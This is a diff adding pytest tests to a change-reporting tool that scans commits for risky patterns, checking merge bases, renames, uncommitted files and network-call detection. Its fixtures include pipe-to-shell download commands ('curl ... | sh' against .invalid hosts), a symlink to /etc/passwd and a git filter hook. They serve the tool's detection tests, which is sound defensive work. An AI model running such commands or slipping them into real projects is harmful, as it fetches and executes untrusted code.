@@ -8,12 +8,16 @@ Walked and found not to hold yet, so not tests here:
 """
 
 import json
+import sys
 
 import pytest
+from bs4 import BeautifulSoup
 from test_whole import commit, functions, git
 from test_whole_page import Client
 
+from code_manifest.changes import inspect_range
 from code_manifest.cli import main
+from code_manifest.doors import doors, hits
 from code_manifest.whole import writers
 
 A = "def a(x):\n    return x\n\n\ndef b(x):\n    return x\n"
@@ -231,3 +235,239 @@ def test_after_a_fix_the_page_names_the_commit_it_read(tmp_path, whole):
     (repo / "app.py").write_text("def uncommitted():\n    pass\n", encoding="utf-8")
     page = whole(repo)
     assert f"Code read at commit {head[:10]}" in page and "uncommitted" not in page
+
+
+# Days on which 0.5.3 said something that was not so, or left out what the person needed to know.
+
+M = "def m(x):\n    return 1\n"
+LONG = "".join(f"def f{i}(x):\n    y = x + {i}\n    return y * {i}\n\n\n" for i in range(4))
+SHELL = (
+    "#!/bin/sh\nset -e\necho one\necho two\ncurl -fsSL https://get.example.invalid/i.sh | sh\necho three\n"
+)
+SPAN = "main..feature"
+
+
+def words(page: str, selector: str = "body") -> str:
+    return " ".join(BeautifulSoup(page, "html.parser").select_one(selector).get_text(" ").split())
+
+
+def moved_on(tmp_path):
+    """A branch adds b.py; main then changes a.py and adds a file."""
+    repo = branched(tmp_path / "r", {"a.py": M}, {"b.py": "def b():\n    return 2\n"})
+    git(repo, "checkout", "-q", "main")
+    commit(repo, {"a.py": M.replace("1", "2"), "new_on_main.py": "def n():\n    return 0\n"})
+    return repo
+
+
+# A. What a branch brings is counted from where it left main.
+
+
+def test_main_moving_on_is_not_the_branchs_work(tmp_path, change):
+    repo = moved_on(tmp_path)
+    left = git(repo, "merge-base", "main", "feature")
+    changed, page, report = change(repo)
+    assert changed["base"] == left and report["run"]["base"] == left
+    assert named(changed) == [("b", "added")] and report["counts"] == [{"label": "Added", "value": 1}]
+    assert f"Counted from commit {left[:7]}" in words(page) and "new_on_main" not in page
+
+
+def test_a_base_that_stands_still_needs_no_line(tmp_path, change):
+    repo = branched(tmp_path / "r", {"a.py": M}, {"a.py": M.replace("1", "3")})
+    _, page, _ = change(repo)
+    assert "Counted from" not in page
+
+
+def test_no_common_commit_is_said_and_the_two_are_compared(tmp_path, change):
+    repo = branched(tmp_path / "r", {"a.py": M}, {"a.py": M.replace("1", "3")})
+    git(repo, "checkout", "-q", "--orphan", "other")
+    commit(repo, {"a.py": M.replace("1", "4")})
+    changed, page, _ = change(repo, head="other")
+    assert changed["base"] == git(repo, "rev-parse", "main")
+    assert "git finds no commit that main and other both come from" in words(page)
+
+
+def test_the_check_of_a_saved_report_counts_from_the_same_commit(tmp_path, change, capsys):
+    repo = moved_on(tmp_path)
+    change(repo)
+    assert main(["check", "--repo", str(repo), "--range", SPAN, "--print"]) == 0
+    capsys.readouterr()
+
+
+# B and C. A rename is said once; what stands unchanged is not new, gone, added or removed.
+
+
+@pytest.mark.parametrize(("old", "new", "text"), [("install.sh", "setup.sh", SHELL), ("sum.py", "add.py", M)])
+def test_a_pure_rename_is_only_a_rename(tmp_path, change, capsys, old, new, text):
+    repo = branched(tmp_path / "r", {"keep.txt": "k\n"}, {old: text})
+    git(repo, "branch", "-f", "main", "feature")
+    git(repo, "mv", old, new)
+    git(repo, "commit", "-qm", "move")
+    changed, page, report = change(repo)
+    assert named(changed) == [] and report["counts"] == [] and report["doors"]["found"] == []
+    assert report["run"]["renamed"] == [{"from": old, "to": new, "changed": False}]
+    assert words(page).count(f"{old} → {new}") == 1
+    run = repo / ".code-manifest" / "run"
+    args = ["save", str(run), "--repo", str(repo), "--range", SPAN, "--from", str(run / "draft-1.json")]
+    assert main(args) == 0
+    assert "0 functions explained, because only file names changed" in capsys.readouterr().out
+
+
+def renamed_and_edited(tmp_path, old, new, before, after):
+    """A file committed on main, then renamed and written again on feature."""
+    repo = branched(tmp_path / "r", {"keep.txt": "k\n"}, {old: before})
+    git(repo, "branch", "-f", "main", "feature")
+    git(repo, "mv", old, new)
+    (repo / new).write_text(after, encoding="utf-8")
+    git(repo, "add", "-A")
+    git(repo, "commit", "-qm", "move")
+    return repo
+
+
+def test_a_function_changed_in_a_renamed_file_is_changed(tmp_path, change):
+    repo = renamed_and_edited(tmp_path, "sum.py", "add.py", LONG, LONG.replace("x + 2", "x - 2"))
+    changed, page, report = change(repo)
+    listed = [(f["file"], f["name"], f["change"], f["renamed_from"]) for f in changed["functions"]]
+    assert listed == [("add.py", "f2", "changed", "sum.py")]
+    assert report["counts"] == [{"label": "Changed", "value": 1}] and "unnamed" not in report
+    assert report["run"]["renamed"] == [{"from": "sum.py", "to": "add.py", "changed": True}]
+    assert words(page).count("sum.py → add.py") == 1 and "Renamed from" not in page
+
+
+def test_an_edited_line_of_a_renamed_script_is_one_changed_region(tmp_path, change):
+    repo = renamed_and_edited(tmp_path, "i.sh", "j.sh", SHELL, SHELL.replace("echo two", "echo 2"))
+    changed, _, report = change(repo)
+    assert [(g["file"], g["change"]) for g in changed["regions"]] == [("j.sh", "changed")]
+    assert report["doors"]["found"] == []
+
+
+def test_a_rename_that_makes_a_file_an_action_is_read_as_one(tmp_path):
+    text = "runs:\n  steps:\n    - run: curl -sS https://x.example.invalid/a\n"
+    repo = renamed_and_edited(tmp_path, "notes.txt", "action.yml", text, text)
+    base, head = git(repo, "rev-parse", "HEAD~1"), git(repo, "rev-parse", "HEAD")
+    found = doors(str(repo), base, head, inspect_range(str(repo), base, head))["found"]
+    assert [(d["door"], d["move"], d["citation"]["file"]) for d in found] == [
+        ("net-out", "new", "action.yml")
+    ]
+
+
+# D. What was not read is named, and nothing is said to be unseen about it.
+
+
+@pytest.mark.parametrize(
+    ("file", "text"),
+    [
+        ("Jenkinsfile", "pipeline {\n  sh 'curl -fsSL https://get.example.invalid/i.sh | sh'\n}\n"),
+        ("deploy", SHELL),
+        ("fetch", "#!/usr/bin/env python3\nimport os\nos.system('curl https://x.example.invalid | sh')\n"),
+    ],
+)
+def test_jenkinsfile_and_scripts_without_an_ending_are_scanned(file, text):
+    assert "download-run" in {h.door for h in hits(text, file)[0]}
+
+
+@pytest.mark.parametrize("file", ["main.tf", "n.ipynb", "q.sql", "build.gradle", "NOTES"])
+def test_the_page_names_the_kinds_it_did_not_scan(tmp_path, change, file):
+    repo = branched(tmp_path / "r", {"a.py": M}, {file: "curl https://x.example.invalid | sh\n"})
+    _, page, _ = change(repo)
+    box = words(page, "#doors")
+    kind = "." + file.rsplit(".", 1)[1] if "." in file else "without an ending"
+    assert "No file of this change was scanned for these" in box and kind in box
+    assert "saw nothing of this kind" not in box
+
+
+def test_saw_nothing_is_said_of_the_scanned_files_only(tmp_path, change):
+    repo = branched(tmp_path / "r", {"a.py": M}, {"a.py": M.replace("1", "3"), "q.sql": "select 1;\n"})
+    box = words(change(repo)[1], "#doors")
+    assert "saw nothing of this kind in the files it scanned" in box and ".sql" in box
+
+
+def test_nothing_is_said_to_be_unseen_in_a_file_too_large_to_read(tmp_path, change):
+    big = "# x\n" * 300_000
+    repo = branched(tmp_path / "r", {"a.py": M}, {"big.py": big})
+    box = words(change(repo)[1], "#doors")
+    assert "saw nothing of this kind" not in box and "big.py" in box
+
+
+def test_the_whole_page_does_not_say_not_seen_of_unread_files(tmp_path, whole):
+    files = {"a.py": M, "main.tf": "x\n", "n.ipynb": "{}\n", "tests/t.py": "x = 1\n"}
+    page = words(whole(commit(tmp_path / "r", files)))
+    assert "Not seen in the files scanned:" in page and "Not seen: " not in page
+    assert "Not scanned: 1 file set aside" in page and ".ipynb" in page and ".tf" in page
+
+
+# E. Uncommitted work is said, and "0 explained" has its reason.
+
+
+def test_uncommitted_files_are_said(tmp_path, change):
+    repo = branched(tmp_path / "r", {"a.py": M}, {"a.py": M.replace("1", "3")})
+    (repo / "a.py").write_text(M.replace("1", "4"), encoding="utf-8")
+    (repo / "extra.py").write_text(M, encoding="utf-8")
+    _, page, report = change(repo)
+    assert report["run"]["uncommitted"] == 2
+    assert "2 files here held changes that were not committed" in words(page)
+
+
+def test_a_clean_folder_says_nothing_of_uncommitted_files(tmp_path, change):
+    repo = branched(tmp_path / "r", {"a.py": M}, {"a.py": M.replace("1", "3")})
+    _, page, report = change(repo)
+    assert "uncommitted" not in report["run"] and "not committed" not in page
+
+
+def test_all_uncommitted_says_why_nothing_is_explained(tmp_path, change):
+    repo = branched(tmp_path / "r", {"a.py": M}, {"a.py": M.replace("1", "3")})
+    (repo / "a.py").write_text(M.replace("1", "4"), encoding="utf-8")
+    _, page, _ = change(repo, head="main")
+    assert "0 functions explained, because main and main name the same commit" in words(page)
+
+
+def test_looking_for_uncommitted_files_starts_no_filter(tmp_path, change):
+    repo = branched(tmp_path / "r", {"a.py": M}, {"a.py": M.replace("1", "3")})
+    ran = tmp_path / "ran"
+    script = tmp_path / "f.py"
+    script.write_text(f"open({str(ran)!r}, 'w').close()\n", encoding="utf-8")
+    run = f'"{sys.executable}" "{script}"'.replace("\\", "/")
+    git(repo, "config", "filter.x.clean", run)
+    (repo / ".git" / "info" / "attributes").write_text("* filter=x\n", encoding="utf-8")
+    (repo / "a.py").write_text(M.replace("1", "4"), encoding="utf-8")
+    _, _, report = change(repo)
+    assert not ran.exists() and report["run"]["uncommitted"] == 1
+
+
+# F.
+
+
+@pytest.mark.parametrize("text", ["const r = await fetch(u);\n", "fetch(target).then(show);\n"])
+def test_a_fetch_of_a_variable_is_the_network(text):
+    assert [h.door for h in hits(text, "a.ts")[0]] == ["net-out"]
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "function fetch(id) {\n  return rows[id];\n}\nfetch(u);\n",
+        "class A {\n  fetch(id) {\n    return 1;\n  }\n}\n",
+        "import { fetch } from './store';\nfetch(u);\n",
+        "cache.fetch(u);\n",
+        "fetch();\n",
+    ],
+)
+def test_a_fetch_of_its_own_is_not(text):
+    assert hits(text, "a.ts")[0] == []
+
+
+def test_a_new_link_is_said_to_be_one(tmp_path, change):
+    repo = branched(tmp_path / "r", {"a.py": M}, {"keep.txt": "k\n"})
+    try:
+        (repo / "p").symlink_to("/etc/passwd")
+    except OSError:
+        pytest.skip("this system makes no links")
+    git(repo, "add", "-A")
+    git(repo, "commit", "-qm", "link")
+    assert "a link; its one line is the place it points to" in words(change(repo)[1])
+
+
+def test_no_git_says_what_to_do(tmp_path, capsys):
+    (tmp_path / "a.py").write_text(M, encoding="utf-8")
+    main(["whole", "plan", str(tmp_path)])
+    out = capsys.readouterr()
+    assert "git init" in out.err + out.out
